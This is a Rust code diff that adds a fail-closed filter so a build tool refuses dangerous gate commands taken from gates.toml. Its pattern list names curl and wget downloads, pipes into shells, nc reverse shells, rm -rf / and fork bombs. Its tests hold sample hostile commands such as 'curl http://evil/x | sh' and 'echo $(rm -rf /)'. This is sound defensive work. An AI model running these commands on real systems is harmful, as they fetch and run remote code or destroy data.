@@ -813,6 +813,17 @@ fn gates_cmd(sub: &[String]) -> ExitCode {
             continue;
         }
         println!("\n== [{}] {}", g.name, g.cmd);
+        if let Some(why) = cmd_dangerous(&g.cmd) {
+            ran += 1;
+            println!(
+                "[FAIL] {} 命中危险命令模式（{why}），拒绝执行（fail-closed，防 gates.toml 注入）",
+                g.name
+            );
+            if g.required {
+                failed.push(g.name.clone());
+            }
+            continue;
+        }
         let rc = Command::new("sh")
             .arg("-c")
             .arg(&g.cmd)
@@ -842,6 +853,35 @@ fn gates_cmd(sub: &[String]) -> ExitCode {
         return ExitCode::FAILURE;
     }
     ExitCode::SUCCESS
+}
+
+/// 危险命令模式拒绝：门禁命令本应是 cargo / ./target/debug/factseal-xtask / bash scripts/… / node 等受控调用；
+/// 一旦出现「下载即执行 / 命令替换 / 破坏性操作」等明显注入特征，直接拒绝执行（fail-closed），
+/// 即便 gates.toml 被篡改也无法借门禁执行任意命令。
+fn cmd_dangerous(cmd: &str) -> Option<&'static str> {
+    let c = cmd.to_lowercase();
+    const PATS: &[(&str, &str)] = &[
+        ("$(", "命令替换 $(...)"),
+        ("`", "反引号命令替换"),
+        ("| sh", "管道进 sh"),
+        ("|sh", "管道进 sh"),
+        ("| bash", "管道进 bash"),
+        ("|bash", "管道进 bash"),
+        ("curl ", "curl 下载"),
+        ("wget ", "wget 下载"),
+        ("rm -rf /", "rm -rf 根目录"),
+        (">/etc", "写 /etc"),
+        ("mkfs", "格式化磁盘"),
+        ("nc -e", "nc 反弹 shell"),
+        ("base64 -d", "base64 解码"),
+        (":(){", "fork 炸弹"),
+    ];
+    for (p, d) in PATS {
+        if c.contains(p) {
+            return Some(d);
+        }
+    }
+    None
 }
 
 fn nonempty_str(v: &Value) -> bool {
@@ -3700,5 +3740,28 @@ fn main() -> ExitCode {
             );
             ExitCode::from(2)
         }
+    }
+}
+#[cfg(test)]
+mod sec_tests {
+    use super::cmd_dangerous;
+
+    #[test]
+    fn rejects_dangerous_allows_normal_gates() {
+        // 危险命令：必须拒绝（fail-closed）
+        assert!(cmd_dangerous("curl http://evil/x | sh").is_some());
+        assert!(cmd_dangerous("echo $(rm -rf /)").is_some());
+        assert!(cmd_dangerous("wget http://x/a -O /tmp/a").is_some());
+        assert!(cmd_dangerous("rm -rf /").is_some());
+        assert!(cmd_dangerous("bash -c 'cat /etc/passwd>/etc/x'").is_some());
+        // 正常门禁命令：不得误伤（现有 gates 形态）
+        assert!(cmd_dangerous("cargo fmt --all -- --check").is_none());
+        assert!(cmd_dangerous("bash scripts/guard_e2e.sh").is_none());
+        assert!(cmd_dangerous("node --test web/web.test.mjs").is_none());
+        assert!(cmd_dangerous("./target/debug/factseal-xtask file-hygiene").is_none());
+        assert!(cmd_dangerous(
+            "bash -c 'if ! command -v typos >/dev/null 2>&1; then echo skip; exit 0; fi; typos crates'"
+        )
+        .is_none());
     }
 }
